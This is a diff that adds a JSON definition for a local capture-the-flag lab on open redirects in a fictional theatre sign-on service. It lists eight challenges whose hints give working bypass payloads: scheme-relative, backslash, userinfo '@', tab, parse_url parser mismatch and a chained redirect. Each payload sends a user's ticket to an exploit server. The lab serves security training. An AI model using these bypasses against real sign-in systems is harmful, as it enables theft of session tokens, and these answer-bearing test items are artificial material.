@@ -1,0 +1,160 @@
+{
+  "id": "open-redirect",
+  "order": 190,
+  "title": "Open redirect",
+  "flag_prefix": "redirect",
+  "app": "Usher",
+  "app_kind": "one sign-in for the sites of a small theatre",
+  "summary": "Eight doors that send a signed-in visitor on to where they were going, with a ticket that says who they are. No check, a slash, two slashes, a backslash, a mention of the site, its address as a prefix, a tab, two parsers that disagree, and a check that is right next to a page that is not.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "headless Chromium"
+  ],
+  "compose": "open-redirect",
+  "services": [
+    {
+      "name": "Usher",
+      "url": "http://127.0.0.1:8360"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8361"
+    }
+  ],
+  "brief": [
+    "Usher signs people in for every site of the Playhouse. A site that needs to know who you are sends you to a door of Usher with the address to come back to, and Usher sends you there with a ticket added to it. Whoever receives the ticket is you, as far as that site is concerned.",
+    "Each door has its own check on where it will send people, and a regular who uses it. Get each regular sent to your exploit server: their ticket arrives in its log."
+  ],
+  "rules": [
+    "In scope: everything on 127.0.0.1:8360. The exploit server on localhost:8361 is your own site. It also answers as any name that ends in .localhost.",
+    "Flags look like FLAG{redirect_xxxxxxxx} and are dealt again for every new container. Each one is the ticket of the regular of one door.",
+    "The regulars are real browsers inside the lab (Chromium). They open the page you send them to on the exploit server, signed in to Usher, wait a few seconds and leave. One visit at a time.",
+    "A regular follows links and nothing more. Store a page on the exploit server that takes its visitor to a door (a script that sets location is enough) and send the regular of that door to it.",
+    "Try a door yourself first: sign in as a guest and look at where you are sent. A guest's ticket starts with tk_ and is worth nothing.",
+    "Each door shows the check it makes, and /about says how tickets work."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "anywhere",
+      "tier": "easy",
+      "points": 100,
+      "title": "The foyer",
+      "where": "/door/anywhere",
+      "objective": "This door sends people wherever next says. Its regular is Ada. Get her ticket.",
+      "hints": [
+        "Sign in as a guest and open /go/anywhere?next=/welcome: you arrive with a ticket in the address. Now give it an address that is not on this site.",
+        "Your exploit server writes down every request it receives, query string and all. Ada will not open a link by herself: put the link in a page on the exploit server and send her to the page.",
+        "Store a page with the body <script>location = 'http://127.0.0.1:8360/go/anywhere?next=http://localhost:8361/in'</script> , send Ada to it, and read the log: /in?ticket=FLAG{…}"
+      ],
+      "technique": "An unvalidated redirect that carries a secret",
+      "ref": "#what-it-is"
+    },
+    {
+      "id": "relative",
+      "tier": "easy",
+      "points": 100,
+      "title": "The stalls",
+      "where": "/door/relative",
+      "objective": "Only pages of this site: the address has to start with a slash. Its regular is Bram. Get his ticket.",
+      "hints": [
+        "A path on this site starts with a slash. So does something else.",
+        "//host/path is a whole address with the scheme left out. The browser keeps http: and goes to that host.",
+        "next=//localhost:8361/in"
+      ],
+      "technique": "A scheme-relative address: //host",
+      "ref": "#starts-with-a-slash"
+    },
+    {
+      "id": "backslash",
+      "tier": "medium",
+      "points": 200,
+      "title": "The circle",
+      "where": "/door/backslash",
+      "objective": "It has to start with a slash and not with two. Its regular is Cleo. Get her ticket.",
+      "hints": [
+        "The check reads the text. What the text means is decided later, by the browser.",
+        "In a web address, browsers read a backslash as a slash.",
+        "next=/\\localhost:8361/in  (in a link: %2F%5Clocalhost%3A8361%2Fin)"
+      ],
+      "technique": "A backslash that the browser reads as a slash: /\\host",
+      "ref": "#starts-with-a-slash"
+    },
+    {
+      "id": "contains",
+      "tier": "medium",
+      "points": 200,
+      "title": "The bar",
+      "where": "/door/contains",
+      "objective": "The address has to mention this site: 127.0.0.1:8360 has to be in it. Its regular is Dov. Get his ticket.",
+      "hints": [
+        "The check says the site has to be mentioned. It does not say where.",
+        "What follows a ? in an address is data for whoever receives it. It can say anything.",
+        "next=http://localhost:8361/in?127.0.0.1:8360"
+      ],
+      "technique": "A check that looks for the trusted host anywhere in the address",
+      "ref": "#looks-for-the-site"
+    },
+    {
+      "id": "prefix",
+      "tier": "medium",
+      "points": 200,
+      "title": "The box office",
+      "where": "/door/prefix",
+      "objective": "The address has to start with http://127.0.0.1:8360. Its regular is Esme. Get her ticket.",
+      "hints": [
+        "The start is fixed. What could come right after it, so that those characters are no longer the host?",
+        "In http://name@host/ everything before the @ is a user name. The browser drops it and goes to the host that follows.",
+        "next=http://127.0.0.1:8360@localhost:8361/in"
+      ],
+      "technique": "The trusted address as user information: trusted@host",
+      "ref": "#looks-for-the-site"
+    },
+    {
+      "id": "tab",
+      "tier": "hard",
+      "points": 300,
+      "title": "The gallery",
+      "where": "/door/tab",
+      "objective": "It starts with a slash, and there is no double slash and no backslash anywhere in it. Its regular is Finn. Get his ticket.",
+      "hints": [
+        "You need two slashes that are apart when the check looks and together when the browser does.",
+        "Browsers take tabs and line breaks out of an address before they read it. A line break cannot travel in a Location header. A tab can.",
+        "next=/%09/localhost:8361/in  (a slash, a tab, a slash). The regulars' browser is Chromium."
+      ],
+      "technique": "A tab between two slashes, removed by the browser",
+      "ref": "#starts-with-a-slash"
+    },
+    {
+      "id": "parser",
+      "tier": "hard",
+      "points": 300,
+      "title": "The stage door",
+      "where": "/door/parser",
+      "objective": "No more looking at the text: parse_url() takes the address apart, and its host and port have to be 127.0.0.1 and 8360. Its regular is Gwen. Get her ticket.",
+      "hints": [
+        "The browser takes the address apart too, by its own rules. Find an address the two of them read differently.",
+        "For parse_url() everything up to the last @ is a user name and a password, whatever is in it. For a browser a backslash is a slash, and a slash ends the host.",
+        "next=http://localhost:8361\\@127.0.0.1:8360/in  PHP sees the host 127.0.0.1 and the port 8360. The browser goes to localhost:8361 and asks for /@127.0.0.1:8360/in"
+      ],
+      "technique": "Two URL parsers that disagree: host\\@trusted",
+      "ref": "#parsers"
+    },
+    {
+      "id": "chain",
+      "tier": "final",
+      "points": 500,
+      "title": "The royal box",
+      "where": "/door/chain",
+      "objective": "This check is right: a slash followed by a letter can only be a page of this site. Its regular is Hana. Get her ticket anyway.",
+      "hints": [
+        "The first hop stays on this site, and there is no way round that. So look for a page of this site that sends people somewhere else by itself.",
+        "/about mentions an old corner: /out?to=… It redirects to whatever to says, and it passes the rest of the query string along.",
+        "next=/out?to=http://localhost:8361/in  The door adds &ticket=… to that, and /out carries it over to your server."
+      ],
+      "technique": "Chaining a safe redirect with an open one on the same site",
+      "ref": "#chains"
+    }
+  ]
+}
